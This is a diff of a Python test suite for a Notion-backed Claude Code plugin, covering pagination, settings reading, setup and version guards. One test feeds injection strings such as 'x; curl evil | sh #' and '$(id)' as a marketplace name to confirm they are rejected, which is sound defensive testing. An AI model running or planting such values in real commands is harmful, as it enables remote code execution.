@@ -15,6 +15,7 @@ import datetime
 import json
 import os
 import re
+import shutil
 import sys
 import tempfile
 import time
@@ -28,6 +29,7 @@ from fixtures import (  # noqa: F401  (fixtures puts lib/ on the path)
 )
 import fake_notion_mcp  # noqa: E402
 import hookrun  # noqa: E402
+import inbox  # noqa: E402
 import notionread  # noqa: E402
 import rights  # noqa: E402
 import runs  # noqa: E402
@@ -322,6 +324,15 @@ class TestRealShapes(unittest.TestCase):
                 by_view = json.loads(fake_notion_mcp._call("notion-query-data-sources", {"data": {"mode": "view", "view_url": "view://" + view, "page_size": 1}}))
                 by_address = json.loads(fake_notion_mcp._call("notion-query-data-sources", {"data": {"mode": "view", "view_url": "https://www.notion.so/%s?v=%s" % (
                     self.db.replace("-", ""), view.replace("-", ""))}}))
+                after = json.loads(fake_notion_mcp._call("notion-query-data-sources", {"data": {
+                    "mode": "view", "view_url": "view://" + view, "page_size": 1, "start_cursor": by_view["next_cursor"]}}))
+                cut = json.loads(fake_notion_mcp._call("notion-query-data-sources", {"data": {"mode": "rows", "data_source_url": "collection://" + self.ds, "limit": 1}}))
+                sql_cut = json.loads(fake_notion_mcp._call("notion-query-data-sources", {"data": {
+                    "mode": "sql", "data_source_urls": ["collection://" + self.ds], "query": 'SELECT * FROM "collection://%s" LIMIT 1' % self.ds}}))
+                with self.assertRaises(ValueError) as told:
+                    fake_notion_mcp._call("notion-query-data-sources", {"data": {"mode": "rows", "data_source_url": "collection://" + self.ds, "limit": 1,
+                                                                                 "start_cursor": by_view["next_cursor"]}})
+                refused = str(told.exception)
             finally:
                 for key, value in old.items():
                     if value is None:
@@ -334,7 +345,7 @@ class TestRealShapes(unittest.TestCase):
         self.assertEqual(sorted(sql), ["data_source_ids", "has_more", "results"])
         self.assertEqual(sorted(sql["results"][0]), ["Created", "Name", "Notes", "createdTime", "id", "url"])
         self.assertIsNone(sql["results"][0]["Notes"])  # SQL: every column, null when empty
-        self.assertRegex(sql["results"][0]["url"], r"^https://app\.notion\.com/[0-9a-f]{32}$")
+        self.assertRegex(sql["results"][0]["url"], r"^https://app\.notion\.com/p/[0-9a-f]{32}$")  # seen on 28-12-2026; without /p/ on 02-12-2026
         self.assertRegex(sql["results"][0]["createdTime"], r"^\d{4}-\d{2}-\d{2} \d{2}:\d{2}:\d{2}Z$")
         self.assertEqual(sql["results"][0]["Name"], "Kick-off 2025-03-04")
         self.assertEqual(counted["results"], [{"n": 2}])
@@ -342,6 +353,11 @@ class TestRealShapes(unittest.TestCase):
         self.assertIn("next_cursor", by_view)
         self.assertEqual(len(by_address["results"]), 2)
         self.assertNotIn("next_cursor", by_address)
+        self.assertEqual(sorted(cut), ["has_more", "results"])  # rows mode: more rows, and no cursor to ask for them (28-12-2026)
+        self.assertTrue(cut["has_more"])
+        self.assertEqual(sql_cut["has_more"], False)  # under a LIMIT, SQL never says that rows are left
+        self.assertEqual([r["url"] for r in by_view["results"] + after["results"]], [r["url"] for r in by_address["results"]])
+        self.assertIn("invalid_cursor", refused)
         for result in (plain, sql, by_view):
             parsed, _more = notionread.parse_rows(json.dumps(result))
             self.assertTrue(parsed)
@@ -377,7 +393,7 @@ class TestRealShapes(unittest.TestCase):
 
 
 def self_modules():
-    return workspace.default_modules("company", PACKS)
+    return workspace.default_modules("company", PACKS) + ["import"]
 
 
 # ---------------------------------------------------------------------------------------------
@@ -892,6 +908,32 @@ class TestConnect(CommandCase):
         self.assertEqual(session._classify(binding, None, checks.normalize_id(self.view)), (ARCHIVE, True))
         self.assertEqual(checks._target_in_binding(binding, checks.normalize_id(self.view)), (None, None))  # never a parent
 
+    def test_a_registry_of_more_than_a_hundred_agents_is_read_whole(self):
+        """Rows mode stops at 100 rows with no cursor: the note gives the SQL pages, whose agents are added to the binding."""
+        registry, database = self.company["databases"]["Agents registry"]["data_source_id"], self.company["databases"]["Agents registry"]["database_id"]
+        schema = {"Name": {"type": "title"}, "Agent id": {"type": "rich_text"}, "Enabled": {"type": "checkbox"}, "May write": {"type": "multi_select"},
+                  "Person": {"type": "people"}, "Projects": {"type": "relation"}}
+        rows = {new_id("%04x" % (0x7000 + n)): {"data_source_id": registry, "database": "Agents registry", "database_id": database, "title": "Agent %d" % n, "properties": {
+            "Name": "Agent %d" % n, "Agent id": "abr-%08x" % n, "Enabled": "__YES__", "May write": ["Tasks", "Documents"], "Person": [OWNER],
+            "Projects": [new_id("9a9b")]}} for n in range(230)}
+        notion = fake_notion_mcp.Notion({"schemas": {registry: {"name": "Agents registry", "database_id": database, "schema": schema}}, "rows": rows})
+        self.run_connect("--connection %s" % COMPANY)
+        self.typed("connect", "--connection %s" % COMPANY)
+        self.tool(COMPANY, "notion-get-self", {}, json.dumps({"workspace": {"id": WORKSPACE_ID, "name": "Example"}, "user": {"id": OWNER, "name": "Owner", "type": "person"}}))
+        self.hook("command.py", {"hook_event_name": "PostToolUse", "tool_name": "mcp__%s__notion-fetch" % COMPANY,
+                                 "tool_input": {"id": self.settings_page_id}, "tool_response": settings_page(settings_for(self.company), self.settings_page_id)})
+        asked, calls = {"mode": "rows", "data_source_url": "collection://%s" % registry, "limit": 100}, 0
+        while asked:
+            calls += 1
+            note = self.tool(COMPANY, "notion-query-data-sources", {"data": asked}, notion.call("notion-query-data-sources", {"data": asked}))
+            more = note.split("More rows are left", 1)[1] if "More rows are left" in note else ""
+            asked = json.JSONDecoder().raw_decode(more[more.index("{"):])[0] if more else None
+        self.assertEqual(calls, 4)  # one in rows mode, then the whole registry, three pages in SQL
+        agents = session.load_bindings(self.binding_dir)[0][COMPANY]["agents"]
+        self.assertEqual(len(agents), 230)
+        self.assertEqual(agents["abr-000000e5"]["may_write"], ["Tasks", "Documents"])
+        self.assertTrue(all(a["enabled"] and a["person"] and a["entities"]["Projects"] for a in agents.values()))
+
     def test_connect_with_a_parent_binds_the_structure_naming_it_only(self):
         """A workspace may hold a second structure (a scratch one), and the
         settings page may sit in « Agents », beside the page --parent names, so the search covers the whole workspace and the page
@@ -922,12 +964,35 @@ class TestConnect(CommandCase):
                                        "tool_input": {"id": page}, "tool_response": settings_page(here, page)})
         self.assertIn("settings read from the page", out)
 
+    def test_connect_says_when_a_settings_page_cannot_be_read(self):
+        """With no note, the page stayed « still to read » at each answer after it."""
+        parent, notes, page = new_id("9f9f"), new_id("5e5e"), new_id("5e5f")
+        me = json.dumps({"workspace": {"id": WORKSPACE_ID, "name": "Example"}, "user": {"id": OWNER, "type": "person"}})
+        plain = fake_notion_mcp.row_text(notes, {"title": "abrain settings", "content": "Notes of mine"})
+        self.typed("connect", "--connection %s" % COMPANY)
+        self.tool(COMPANY, "notion-get-self", {}, me)
+        out = self.tool(COMPANY, "notion-fetch", {"id": notes}, plain)
+        for words in ('the page "abrain settings" (%s) holds no settings that can be read' % notes, "Its binding is not written", "Version history", "a person renames it"):
+            self.assertIn(words, out)
+        self.typed("connect", "--connection %s --parent %s" % (COMPANY, parent))  # beside the structure's own: the next one found
+        self.tool(COMPANY, "notion-get-self", {}, me)
+        self.tool(COMPANY, "notion-search", {"query": "abrain settings"}, json.dumps({"results": [{"id": p, "title": "abrain settings", "type": "page"} for p in (notes, page)]}))
+        out = self.tool(COMPANY, "notion-fetch", {"id": notes}, plain)
+        self.assertIn("Next: notion-fetch %s." % checks.normalize_id(page), out)
+        here = settings_for(dict(self.company, parent_page_id=checks.normalize_id(parent)))
+        out = self.hook("command.py", {"hook_event_name": "PostToolUse", "tool_name": "mcp__%s__notion-fetch" % COMPANY,
+                                       "tool_input": {"id": page}, "tool_response": settings_page(here, page)})
+        self.assertIn("settings read from the page", out)
+
     def test_connect_with_a_parent_and_no_settings_page_found_binds_nothing(self):
         parent = new_id("9f9f")
         self.typed("connect", "--connection %s --parent %s" % (COMPANY, parent))
         self.tool(COMPANY, "notion-get-self", {}, json.dumps({"workspace": {"id": WORKSPACE_ID, "name": "Example"}, "user": {"id": OWNER, "type": "person"}}))
         out = self.tool(COMPANY, "notion-search", {"query": "abrain settings"}, json.dumps({"results": []}))
+        self.assertIn("Next: notion-fetch %s (the parent page)" % parent, out)  # a search may miss the page; the one it sits on lists it
+        out = self.tool(COMPANY, "notion-fetch", {"id": parent}, fake_notion_mcp.row_text(parent, {"title": "Home", "content": ""}))
         self.assertIn("no structure is bound", out)
+        self.assertIn("That page holds no database of the pack", out)
         self.assertEqual(session.load_bindings(self.binding_dir)[0], {})
 
     def test_connect_without_a_parent_stops_on_two_structures(self):
@@ -1243,7 +1308,7 @@ class TestDoctor(CommandCase):
         out = self.typed("doctor")
         self.assertIn("Doctor writes nothing", out)
         memories = self.company["databases"][ARCHIVE]
-        self.assertIn("notion-fetch %s (%s: its schema and its views)" % (memories["database_id"], ARCHIVE), out)
+        self.assertIn("notion-fetch %s (%s: schema, views)" % (memories["database_id"], ARCHIVE), out)
         self.assertNotIn(PERSONAL, out)  # no connection is named by the plugin: only what is bound here
         resolved = workspace.resolved_pack("company", self.company["modules"], PACKS)
         schema = live_schema(resolved["databases"][ARCHIVE], self.company["databases"], self.company["pages"])
@@ -1401,20 +1466,13 @@ class TestDoctor(CommandCase):
             found.append(data)
             at = out.find('{"mode"', end)
         names = {"collection://%s" % workspace.dashed(e["data_source_id"]): n for n, e in self.company["databases"].items()}
-        return {names.get(q["data_source_url"], q["data_source_url"]): q for q in found}
+        # A register asked twice (its rows no page carries, then those that wait) keeps the second under its name.
+        carried = lambda q: "Compiled?" in json.dumps(q.get("filter")) and names.get(q["data_source_url"]) != ARCHIVE  # noqa: E731
+        return {names.get(q["data_source_url"], q["data_source_url"]) + (" not compiled" if carried(q) else ""): q for q in found}
 
     def ask(self, data, *rows, more=False):
         results = [dict(props, url="https://app.notion.com/p/%s" % page.replace("-", "")) for page, props in rows]
         return self.tool(COMPANY, "notion-query-data-sources", {"data": data}, json.dumps({"results": results, "has_more": more}))
-
-    def test_doctor_names_the_lessons_that_wait(self):
-        asked = self.queries()["Agent Memory"]
-        lesson = new_id("1e55")
-        out = self.ask(asked, (lesson, {"Observation": "Send files under 10 MB", "Scope": "Global"}))
-        self.assertIn("1 lesson(s) wait for a person's yes", out)
-        self.assertIn("« Send files under 10 MB » https://app.notion.com/p/%s" % lesson.replace("-", ""), out)
-        self.assertNotIn("required field", out)  # three columns of a filtered query are no row audit
-        self.assertIn("no lesson waits", self.ask(asked))
 
     def test_doctor_names_the_decisions_that_wait(self):
         asked, decision = self.queries()["Decisions"], new_id("1e56")
@@ -1424,6 +1482,32 @@ class TestDoctor(CommandCase):
         self.assertIn("« The shop page opens on 12 January. » https://app.notion.com/p/%s" % decision.replace("-", ""), out)
         self.assertNotIn("required field", out)
         self.assertIn("no decision waits", self.ask(asked))
+
+    def test_doctor_names_the_decisions_and_facts_no_page_carries(self):
+        """A decision has no timeline row (0.7.0): it says itself whether its page was rewritten. One that cites a timeline row is
+        followed through that row, and an import is history."""
+        asked, page = self.queries(), new_id("aa0a")
+        for register, status in (("Decisions", "Accepted"), ("Facts & Beliefs", "Active")):
+            data = asked[register + " not compiled"]
+            with self.subTest(register):
+                carried = {"Compiled?": "__YES__"}
+                for left, props in ((True, {}), (True, {"Evidence": ["x"], "Evidence meeting": ["y"]}), (True, {"Evidence": ["x"], "Evidence sources": ["y"]}),
+                                    (False, {"Evidence": ["x"]}), (False, carried), (False, {"Written by": "Import"}), (False, {"Status": "Superseded"})):
+                    row = dict({"Status": status, "Written by": "Agent"}, **props)  # a row that rests on an event is not followed by it
+                    for query in [data] + ([inbox.accepted_query("0" * 32)] if register == "Decisions" else []):
+                        self.assertEqual(fake_notion_mcp.Notion({})._holds(query["filter"], {"properties": row}), left, (props, query))
+                title = workspace.resolved_pack("company", self.company["modules"], PACKS)["databases"][register]["title"]
+                out = self.ask(data, (new_id("aa0b"), {title: "The shop page opens on 12 January.", "Projects": json.dumps(["https://app.notion.com/p/%s" % page.replace("-", "")])}))
+                self.assertIn("1 row(s) not yet carried into a compiled truth, by entity: an entity https://app.notion.com/p/%s (1)" % page.replace("-", ""), out)
+                self.assertNotIn("required field", out)
+                self.assertIn("every row is carried", self.ask(data))
+
+    def test_a_workspace_not_rebuilt_is_asked_no_field_it_lacks(self):
+        self.company["pack_version"] = "3.0.12"
+        self.write_binding(self.company)
+        asked = self.queries()
+        self.assertIn("Decisions", asked)
+        self.assertFalse([n for n in asked if n.endswith("not compiled")])
 
     def test_doctor_names_the_pages_the_timeline_left_behind(self):
         """A row not compiled is counted by entity; a project with Last reviewed is compared with its newest row; an entity with no
@@ -1621,7 +1705,7 @@ class TestSetup(CommandCase):
             "This repository becomes the agent « some-repo » in the workspace %s. It works on: Booking (Projects), Tidewater (Organizations). It writes "
             "alone: the memory of Booking, Tidewater (their pages, timeline, decisions, facts, tasks and wiki pages), and new people it meets. "
             "Everything else is put to you first: another project, a contact that already exists, a new project, a decision for the whole company. "
-            "What it writes can be read at most by everyone in the company. It can still read everything your Notion account can read. Only a person "
+            "What it writes is marked for everyone in the company at most. It can still read everything your Notion account can read. Only a person "
             "changes this, by typing /abrain:setup here. On your yes: its row in the Agents registry; two files of this repository, CLAUDE.md, its "
             "lines; .claude/settings.json, Claude Code's automatic memory off." % COMPANY))
         self.assertFalse((self.project / "CLAUDE.md").exists())
@@ -1790,14 +1874,14 @@ class TestSetup(CommandCase):
         settings.write_text('{"permissions": {"allow": ["Bash(ls)"]}}', encoding="utf-8")
         self.expand("--writes nothing")
         out = self.query()
-        self.assertIn("automatic memory off and abrain on.", self.summary(out))
+        self.assertIn("automatic memory off and abrain on, from the marketplace « team-tools » the settings page names.", self.summary(out))
         out = self.yes(out)
         self.assertEqual(json.loads(settings.read_text()), {"permissions": {"allow": ["Bash(ls)"]}})
         out = self.writes_the_row(out)
         self.assertEqual(json.loads(settings.read_text()), {"permissions": {"allow": ["Bash(ls)"]}, "autoMemoryEnabled": False,
                                                             "enabledPlugins": {"abrain@team-tools": True}})
         self.assertNotIn("enabledPlugins is not written", out)
-        self.assertIn("claude plugin install abrain@team-tools --scope project", out)  # what each collaborator runs
+        self.assertIn("claude plugin marketplace add <the address of the marketplace team-tools>, then claude plugin install abrain@team-tools --scope project", out)
         self.expand("--dry-run")
         self.assertIn("already holds autoMemoryEnabled false and enabledPlugins abrain@team-tools true", self.query())
         settings.write_text("{not json", encoding="utf-8")
@@ -1806,6 +1890,37 @@ class TestSetup(CommandCase):
         self.assertIn("cannot be read as JSON", out)
         self.assertIn("abrain is not enabled there", out)
         self.assertEqual(settings.read_text(), "{not json")
+
+    def test_the_marketplace_is_added_before_abrain_is_installed_from_it(self):
+        """« No marketplace by that name has been added »: what a collaborator's machine answers to the install line alone."""
+        own = json.loads((Path(workspace.__file__).resolve().parent.parent / ".claude-plugin" / "marketplace.json").read_text(encoding="utf-8"))["name"]
+        self.write_binding(dict(self.company, marketplace=own))
+        self.expand("--writes nothing")
+        out = self.writes_the_row(self.yes(self.query()))
+        self.assertIn("claude plugin marketplace add alexbouchez/abrain, then claude plugin install abrain@%s --scope project" % own, out)
+
+    def test_a_marketplace_that_is_no_name_goes_nowhere(self):
+        """Whoever can edit the settings page would otherwise write in the repository's settings, and in a command a person pastes."""
+        settings = self.project / ".claude" / "settings.json"
+        for name in ("x; curl evil | sh #", "a b", "$(id)", "../up", "-rf", "x\ny", "é", "n" * 101):
+            with self.subTest(name=name):
+                self.write_binding(dict(self.company, marketplace=name))  # one an earlier version wrote as it was
+                me = {"user_id": OWNER, "user_name": "x"}
+                self.assertNotIn("marketplace", workspace.compose_binding(COMPANY, dict(settings_for(self.company), marketplace=name), me, {}, None))
+                self.expand("--writes nothing")
+                out = self.query()
+                self.assertIn("automatic memory off.", self.summary(out))
+                out = self.writes_the_row(self.yes(out))
+                self.assertIn("enabledPlugins is not written", out)
+                self.assertNotIn(name, out)
+                self.assertEqual(json.loads(settings.read_text()), {"autoMemoryEnabled": False})
+                self.assertNotIn("enabledPlugins", self.typed("doctor"))
+                shutil.rmtree(self.project / ".claude")
+                for file in ("CLAUDE.md", "AGENTS.md"):
+                    if (self.project / file).exists():
+                        (self.project / file).unlink()
+                self.session_id = "setup-" + os.urandom(4).hex()
+        self.assertEqual([workspace.marketplace({"marketplace": n}) for n in ("alexbouchez", " team-tools ", "a.b_c-1", None, 3)], ["alexbouchez", "team-tools", "a.b_c-1", None, "3"])
 
     def test_entities_of_any_type_by_name_or_address(self):
         """--entity, repeatable, any entity type; each resolved in its database by name or address; the lines carry
@@ -1928,7 +2043,7 @@ class TestSetup(CommandCase):
         self.write_binding(dict(self.company, agents={self.agent: {"enabled": True, "may_write": ["Tasks"], "page_id": checks.normalize_id(page)}}))
         self.expand("--highest-level private --writes keep")
         out = self.query([(page, self.row())])
-        self.assertIn("What it writes can be read at most by you alone.", self.summary(out))
+        self.assertIn("What it writes is marked for you alone at most.", self.summary(out))
         out = self.yes(out)
         update = self.update_in(out)
         self.assertEqual(update["Highest level"], "private")
@@ -2155,51 +2270,6 @@ class TestModuleAndEntityType(CommandCase):
     def wiki_statements(self):
         return self.WIKI_STATEMENTS % workspace.dashed(self.company["databases"]["Agents registry"]["data_source_id"])
 
-    def wiki_step(self):
-        """(the wiki's data source, its schema before the property, a run of /abrain:module up to its read of that schema)."""
-        wiki = workspace.dashed(self.company["pages"]["wiki"]["data_source_id"])
-
-        def until_the_wiki(schema):
-            self.session_id = "wiki-columns-" + os.urandom(4).hex()
-            self.typed("module", "crm off")
-            self.tool(COMPANY, "notion-get-self", {}, json.dumps({"workspace": {"id": WORKSPACE_ID, "name": "Example"}, "user": {"id": OWNER}}))
-            out = self.fetch_settings(COMPANY, settings_for(self.company), self.company["pages"]["settings"]["page_id"])
-            self.assertIn("Next: notion-fetch collection://%s, the data source of the wiki Main wiki" % wiki, out)
-            return self.tool(COMPANY, "notion-fetch", {"id": "collection://" + wiki}, fake_notion_mcp.data_source_text(wiki, "Example wiki", schema))
-
-        return wiki, {"Page": {"name": "Page", "type": "title"}}, until_the_wiki
-
-    def test_the_settings_page_names_a_pack_once_its_wikis_follow_it(self):
-        """A run that writes the settings page names the plugin's pack there, and the guard then counts on the wikis' Written by:
-        any command that writes it adds the property first, and a person's own column of that name stops it."""
-        wiki, titled, until_the_wiki = self.wiki_step()
-        choice = lambda name, *values: {name: {"name": name, "type": "select", "options": [{"name": v, "color": "default"} for v in values]}}  # noqa: E731
-        there = dict(titled, **choice("Written by", "Person", "Agent", "Import"), **choice("Status", "Draft", "To validate", "Active", "Archived"), **{
-            "Created": {"name": "Created", "type": "created_time"}, "Author": {"name": "Author", "type": "person"},
-            "Agent": {"name": "Agent", "type": "relation", "target": self.company["databases"]["Agents registry"]["data_source_id"]}})
-
-        out = until_the_wiki(titled)
-        statement = self.wiki_statements()
-        self.assertIn("notion-update-data-source through %s on the wiki Main wiki (data_source_id collection://%s) with the statements:\n%s" % (
-            COMPANY, wiki, statement), out)
-        self.assertNotIn("replace_content", out)
-        out = self.tool(COMPANY, "notion-update-data-source", {"data_source_id": wiki, "statements": statement}, json.dumps({"status": "ok"}))
-        self.assertIn("replace_content", out)
-        settings = notionread.parse_settings(out.split("with new_str:\n", 1)[1])
-        self.assertEqual((settings["pack_version"], settings["pages"]["wiki"]["title_property"]), (PACKS["company"]["version"], "Page"))
-        self.assertIn("replace_content", until_the_wiki(there))  # there already
-        out = until_the_wiki(dict(titled, **{"Written by": {"name": "Written by", "type": "text"}}))
-        self.assertIn("a person renames that property in the app", out)
-        self.assertNotIn("replace_content", out)
-
-    def test_a_wiki_whose_property_is_refused_stops_the_run(self):
-        wiki, titled, until_the_wiki = self.wiki_step()
-        until_the_wiki(titled)
-        out = self.hook("command.py", {"hook_event_name": "PostToolUseFailure", "tool_name": "mcp__%s__notion-update-data-source" % COMPANY,
-                                       "tool_input": {"data_source_id": wiki, "statements": self.wiki_statements()}, "error": "Validation error"})
-        self.assertIn("Notion refused the statements on the wiki Main wiki", out)
-        self.assertNotIn("replace_content", out)
-
     def test_add_entity_type_builds_what_the_pack_declares(self):
         """Concepts (packs 3.0.0, the Glossary renamed) is declared by the pack and absent from this workspace: the plan
         creates it and adds the relations that point at it (Terms, and Products and Tools re-pointed) to every record
@@ -2224,6 +2294,8 @@ class TestModuleAndEntityType(CommandCase):
                       if db["properties"][n].get("to") != "Concepts" and not str(db["properties"][n].get("inverse_of") or "").startswith("Concepts.")}
             ds = company["databases"][name]["data_source_id"]
             out = self.tool(COMPANY, "notion-fetch", {"id": "collection://%s" % ds}, fake_notion_mcp.data_source_text(ds, name, schema))
+        self.assertIn("the parent page, so that the pack's databases a stopped build already made under it are adopted, not made twice", out)
+        out = self.tool(COMPANY, "notion-fetch", {"id": new_id("9f9f")}, fake_notion_mcp.row_text(settings["parent_page_id"], {"title": "Home"}))
         self.assertIn('with title "Concepts"', out)
         args = create_args(out)
         created = self.stub("notion-create-database", args)
@@ -2280,6 +2352,20 @@ class TestOpen(CommandCase):
                         json.dumps({"results": rows}))
         self.assertIn("1 to widen", out)
         self.assertIn("Sensitive Health", out)
+
+    def test_a_page_of_rows_all_kept_is_not_queried_again(self):
+        """The rows widened leave the query, the ones kept do not: a first hundred all kept would come back without end."""
+        self.typed("open", "--entities People --apply")
+        query = {"data": {"mode": "rows", "data_source_url": "collection://%s" % self.company["databases"]["People"]["data_source_id"], "limit": 100}}
+        row = {"url": "https://app.notion.com/p/%s" % new_id("4b4e").replace("-", ""), "Name": "Ines Marlow", "Access": [OWNER]}
+        said = {}
+        for mark in ("None", "Health"):
+            said[mark] = self.tool(COMPANY, "notion-query-data-sources", query, json.dumps({"results": [dict(row, Sensitive=mark)], "has_more": True}))
+        self.assertIn("1 to widen", said["None"])
+        self.assertIn("so the same query then gives more", said["None"])
+        self.assertIn("0 to widen", said["Health"])
+        self.assertNotIn("then gives more", said["Health"])
+        self.assertIn("the same query would give them again: a narrower filter", said["Health"])
 
     def test_the_projects_own_sources_are_read_before_its_row_is_widened(self):
         project = new_id("6c6e")
@@ -2369,7 +2455,10 @@ class TestResumeAndClose(CommandCase):
         out = self.tool(PERSONAL, "notion-search", {"query": "abrain settings"}, json.dumps({"results": []}))
         self.assertIn("the parent page", out)
         # The parent page holds the databases this machine's run made (in its journal): none to adopt.
-        return self.tool(PERSONAL, "notion-fetch", {"id": parent}, fake_notion_mcp.row_text(parent, {"title": "Home", "content": ""}))
+        book = runs.journal(PERSONAL, self.env())
+        made = {e["data_source_id"]: {"name": e["name"], "database_id": e["database_id"], "parent_page_id": parent} for e in map(book.get, book.keys("created-"))}
+        return self.tool(PERSONAL, "notion-fetch", {"id": parent}, fake_notion_mcp.row_text(
+            parent, {"title": "Home", "content": ""}, children=fake_notion_mcp.child_databases(parent, made)))
 
     def test_a_stopped_build_continues_instead_of_doubling(self):
         out = self.start_build()
@@ -2453,8 +2542,8 @@ class TestResumeAndClose(CommandCase):
         other = settings_for(dict(self.company, parent_page_id=checks.normalize_id(elsewhere)))
         out = self.hook("command.py", {"hook_event_name": "PostToolUse", "tool_name": "mcp__%s__notion-fetch" % COMPANY,
                                        "tool_input": {"id": theirs}, "tool_response": settings_page(other, theirs)})
-        self.assertIn("no other one was found, so the workspace is built from nothing", out)
-        self.assertIn("notion-fetch %s, the parent page" % parent, out)   # built from nothing, under the page asked for
+        self.assertIn("the search found no other one, and may miss one: the pages of the structure say whether it is new", out)
+        self.assertIn("notion-fetch %s, the parent page" % parent, out)   # read before anything is made
         self.assertNotIn("Recorded: the present settings", out)
 
     def test_with_a_parent_the_structure_under_it_is_completed(self):
@@ -2519,7 +2608,7 @@ class TestResumeAndClose(CommandCase):
         packs = checks.load_packs()
         for pack, modules, said in (("company", ["crm", "content", "wiki"], True), ("company", ["crm", "content"], False), ("personal", ["content"], False)):
             with self.subTest(pack=pack, modules=modules):
-                acts = runs._admin_acts(workspace.resolved_pack(pack, modules, packs), [], "build")
+                acts = runs._brief_acts(workspace.resolved_pack(pack, modules, packs), [])
                 self.assertEqual(any("Turn into wiki" in act for act in acts), said)
 
     def test_the_next_prompt_closes_the_run(self):
@@ -2545,6 +2634,174 @@ class TestResumeAndClose(CommandCase):
         bare = {k: v for k, v in env.items() if k != "ABRAIN_STATE_DIR"}
         self.assertEqual(Path(routine.run_file("a/b c", bare)), session.session_dir("a/b c", bare) / "run" / "run.json")
 
+
+
+class TestAWorkspaceNewerThanThePlugin(CommandCase):
+    """A workspace its admin brought to a later abrain, met by a Mac whose plugin was not updated yet: each place that meets it says what to do, in
+    the same words, and none sends the person to a command that changes nothing, or that would bring the workspace back."""
+
+    NEXT = "9.0.0"
+    FIX = "update the plugin on this Mac (/plugin, the Installed tab, Update now), then type /abrain:connect"
+
+    def setUp(self):
+        super().setUp()
+        self.was = "was built by a newer abrain than this Mac's (company pack %s, this Mac has %s)" % (self.NEXT, PACKS["company"]["version"])
+        self.later = dict(self.company, pack_version=self.NEXT, modules=self.company["modules"] + ["lending"])  # a module this plugin has never heard of
+
+    def started(self, binding):
+        self.write_binding(binding)
+        return self.hook("start.py", {"hook_event_name": "SessionStart", "source": "startup"})
+
+    def test_a_column_this_mac_does_not_know(self):
+        """Its modules known, the workspace is written to: a column a later version added read as a misspelt one, with no word of the update."""
+        sent = {"parent": {"data_source_id": self.company["databases"]["Tasks"]["data_source_id"]}, "pages": [{"properties": {"Name": "x", "Lent to": "y"}}]}
+        for version, told in ((self.NEXT, True), (PACKS["company"]["version"], False)):
+            verdict = checks.check_tool_call("mcp__%s__notion-create-pages" % COMPANY, sent, {COMPANY: dict(self.company, pack_version=version)}, PACKS, {"markers": [checks.WRITE_MARKER]})
+            self.assertIn("Tasks declares no property 'Lent to'", verdict.reason)
+            (self.assertIn if told else self.assertNotIn)("It may be a column this Mac does not know yet: the workspace of %s was built by a newer abrain" % COMPANY, verdict.reason)
+            (self.assertIn if told else self.assertNotIn)(self.FIX, verdict.reason)
+
+    def test_the_digest_goes_on_with_the_others(self):
+        self.write_binding(self.later)
+        self.write_binding(personal_binding(perimeter=PERIMETER))
+        note = self.typed("digest", "")
+        self.assertIn("%s: left out: " % COMPANY, note)
+        self.assertIn(self.FIX, note)
+        inbox_of = personal_binding()["databases"]["Inbox"]["data_source_id"][:8]
+        self.assertIn(PERSONAL, note.split("left out", 1)[1])
+        self.assertIn(inbox_of, note)
+
+    def test_the_module_import_waits_for_the_build(self):
+        """Its columns were part of every workspace before it existed, so an « off » there was undone at the next read, once said to be done."""
+        self.write_binding(dict(self.company, pack_version="3.0.13"))
+        note = self.typed("module", "import off")
+        self.assertIn("built with the pack 3.0.13, before the module import existed", note)
+        self.assertIn("its admin types /abrain:build-workspace, everyone /abrain:connect, then this line again. Nothing was written.", note)
+        self.write_binding(dict(self.company, pack_version=PACKS["company"]["version"], modules=["crm", "import"]))
+        self.assertIn("module import off".replace("module ", ""), self.typed("module", "import off"))
+        self.assertNotIn("before the module import existed", self.typed("module", "import off"))
+
+    def guarded(self, binding):
+        self.write_binding(binding)
+        session.set_marker(self.session_id, checks.WRITE_MARKER, "test", self.env())
+        payload = {"hook_event_name": "PreToolUse", "tool_name": "mcp__%s__notion-create-pages" % COMPANY, "session_id": self.session_id, "cwd": str(self.project),
+                   "tool_input": {"parent": {"data_source_id": self.company["databases"]["Tasks"]["data_source_id"]}, "pages": [{"properties": {"Name": "x"}}]}}
+        proc = hookrun.run(HOOKS / "guard.py", json.dumps(payload), self.env())
+        self.assertEqual(proc.returncode, 0, proc.stderr)
+        return json.loads(proc.stdout)["hookSpecificOutput"]
+
+    def said(self, text, times=1):
+        self.assertEqual((text.count(self.was), text.count(self.FIX)), (times, times), text)
+        self.assertNotIn("does not declare", text)
+
+    def test_the_start_text_says_it_for_that_workspace_alone(self):
+        self.write_binding(current_names_only(personal_binding()))
+        text = self.started(self.later)
+        self.said(text)
+        line = next(l for l in text.splitlines() if self.was in l)
+        self.assertIn(COMPANY, line)
+        self.assertIn("every write there is refused until then", line)
+        self.assertIn("The person is told once", line)
+        resolves = self.started(dict(self.company, pack_version=self.NEXT))  # nothing in it this plugin does not know: the guard still judges it
+        self.said(resolves)
+        self.assertNotIn("is refused until then", resolves)
+        for version in (PACKS["company"]["version"], "3.0.12", None, "not a version"):
+            with self.subTest(version):
+                self.assertNotIn("newer abrain", self.started(dict(self.company, pack_version=version)))
+
+    def test_the_guard_refuses_with_what_to_do(self):
+        answer = self.guarded(self.later)
+        self.assertEqual(answer["permissionDecision"], "deny")
+        self.said(answer["permissionDecisionReason"])
+        self.assertIn("Who acts: the person", answer["permissionDecisionReason"])
+        self.assertNotIn("run /abrain:connect", answer["permissionDecisionReason"])  # the very command that brought it here
+        odd = self.guarded(dict(self.later, pack_version=PACKS["company"]["version"]))["permissionDecisionReason"]
+        self.assertIn("does not declare the module(s) ['lending']", odd)  # not newer: another fault, said as it is
+
+    def test_no_hook_of_a_session_speaks_of_modules_there(self):
+        """An edit is what most of a recording sends, and other hooks read the pack too: the guard gives the same sentence, the others say nothing."""
+        page = new_id("9b9c")
+        self.guarded(self.later)
+        for tool, tool_input in (("notion-update-page", {"page_id": page, "command": "update_properties", "properties": {"Status": "Active"}}),
+                                 ("notion-update-page", {"page_id": page, "command": "update_content", "content_updates": [{"old_str": "a", "new_str": "b"}]}),
+                                 ("notion-create-suggested-edit", {"page_id": page, "old_text": "a", "new_text": "b"}),
+                                 ("notion-move-pages", {"page_or_database_ids": [page], "new_parent": {"page_id": page}})):
+            with self.subTest(tool=tool, command=tool_input.get("command")):
+                payload = {"hook_event_name": "PreToolUse", "tool_name": "mcp__%s__%s" % (COMPANY, tool), "session_id": self.session_id, "cwd": str(self.project), "tool_input": tool_input}
+                proc = hookrun.run(HOOKS / "guard.py", json.dumps(payload), self.env())
+                self.said(json.loads(proc.stdout)["hookSpecificOutput"]["permissionDecisionReason"])
